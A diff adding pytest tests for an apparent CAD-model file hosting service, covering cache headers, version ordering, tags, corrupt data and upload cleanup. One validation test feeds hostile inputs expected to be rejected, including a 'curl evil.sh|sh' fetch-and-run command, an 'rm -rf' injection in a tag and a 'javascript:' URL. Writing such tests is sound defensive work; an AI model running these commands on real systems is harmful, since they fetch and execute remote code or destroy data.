@@ -92,7 +92,11 @@ def test_upload_then_browse_and_download(client):
     assert v["pr"] is None and v["uploaded_at"].endswith("Z")
 
     f = client.get(f"/files/demo/{SHA_A}/bracket.stl")
-    assert f.content == b"solid a" and "immutable" in f.headers["cache-control"]
+    assert f.content == b"solid a" and f.headers["cache-control"] == "no-cache"
+    assert f.headers["x-content-type-options"] == "nosniff"
+    assert f.headers["content-security-policy"] == "sandbox"
+    assert f.headers["etag"]
+    assert client.head(f"/files/demo/{SHA_A}/bracket.stl").status_code == 200
     assert f.headers["access-control-allow-origin"] == "*"
     d = client.get(f"/files/demo/{SHA_A}/bracket.stl?download=1")
     assert 'filename="demo-bracket.stl"' in d.headers["content-disposition"]
@@ -210,3 +214,68 @@ def test_api_is_typed(client):
     assert {p["name"] for p in upload["parameters"]} >= {"model", "commit", "ref", "pr", "tag"}
     assert "application/gzip" in upload["requestBody"]["content"]
     assert upload["security"]
+
+
+def test_latest_follows_commit_order_not_upload_order(client):
+    put(client, sha=SHA_A, ref="main", committed_at="2026-01-01T10:00:00Z", files=model_files(b"old"))
+    put(client, sha=SHA_B, ref="main", committed_at="2026-02-01T10:00:00Z", files=model_files(b"new"))
+    assert client.get("/files/demo/latest/bracket.stl").content == b"new"
+    # CI re-run of the older commit: uploaded last, still not the latest
+    put(client, sha=SHA_A, ref="main", committed_at="2026-01-01T10:00:00Z", files=model_files(b"old"))
+    assert client.get("/files/demo/latest/bracket.stl").content == b"new"
+    assert client.get("/api/models/demo").json()["latest"] == SHA_B
+    assert [v["commit"] for v in client.get("/api/models/demo").json()["versions"]] == [SHA_B, SHA_A]
+
+
+def test_tag_survives_rerun_and_can_move(client):
+    put(client, sha=SHA_A, tag="v1.0.0", files=model_files(b"A"))
+    put(client, sha=SHA_A, ref="main", files=model_files(b"A"))          # branch build re-run
+    assert client.get("/files/demo/v1.0.0/bracket.stl").content == b"A"
+    put(client, sha=SHA_B, tag="v1.0.0", files=model_files(b"B"))         # tag re-pushed elsewhere
+    assert client.get("/files/demo/v1.0.0/bracket.stl").content == b"B"
+    assert client.get(f"/api/models/demo/versions/{SHA_A}").json()["tag"] is None
+    assert client.get("/files/demo/v1.0.0.zip").status_code == 200
+
+
+def test_republished_commit_is_not_served_stale(client):
+    put(client, files=model_files(b"first"))
+    first = client.get(f"/files/demo/{SHA_A}/bracket.stl")
+    put(client, files=model_files(b"second build"))
+    second = client.get(f"/files/demo/{SHA_A}/bracket.stl")
+    assert second.content == b"second build"
+    assert "immutable" not in second.headers["cache-control"]
+    assert first.headers["etag"] != second.headers["etag"]
+
+
+def test_upload_metadata_cannot_carry_scripts_or_shell(client):
+    assert put(client, run_url="javascript:alert(1)").status_code == 422
+    assert put(client, run_url="http://insecure.example/run").status_code == 422
+    assert put(client, repo="not a repo").status_code == 422
+    assert put(client, tag="v1; rm -rf").status_code == 422
+    evil = "x; curl evil.sh|sh #"
+    manifest = {evil: {"stl": "a.stl", "step": "a.step", "bbox_mm": [1, 1, 1], "volume_cm3": 1}}
+    assert put(client, files={"manifest.json": json.dumps(manifest).encode(),
+                              "a.stl": b"x"}).status_code == 422
+    assert put(client, files={"a b;c.stl": b"x"}).status_code == 422
+    assert put(client, files={".hidden/x.stl": b"x"}).status_code == 422
+    assert client.get("/api/models").json()["models"] == []
+    assert put(client, run_url="https://github.com/me/repo/actions/runs/1").status_code == 200
+
+
+def test_bad_requests_and_corrupt_data_do_not_500(client, tmp_path):
+    put(client, sha=SHA_A)
+    put(client, sha=SHA_B)
+    assert client.get(f"/files/demo/{SHA_A}/%00").status_code == 404
+    assert client.get(f"/files/demo/{SHA_A}/" + "a" * 5000).status_code == 404
+    (tmp_path / "models" / "demo" / SHA_B / "meta.json").write_text("{ truncated")
+    listed = client.get("/api/models/demo")
+    assert listed.status_code == 200
+    assert [v["commit"] for v in listed.json()["versions"]] == [SHA_A]
+    assert client.get("/api/models").status_code == 200
+
+
+def test_interrupted_uploads_are_swept_at_startup(tmp_path):
+    leftover = tmp_path / "models" / "demo" / ".upload-abc"
+    leftover.mkdir(parents=True)
+    create_app(tmp_path, token=TOKEN)
+    assert not leftover.exists()
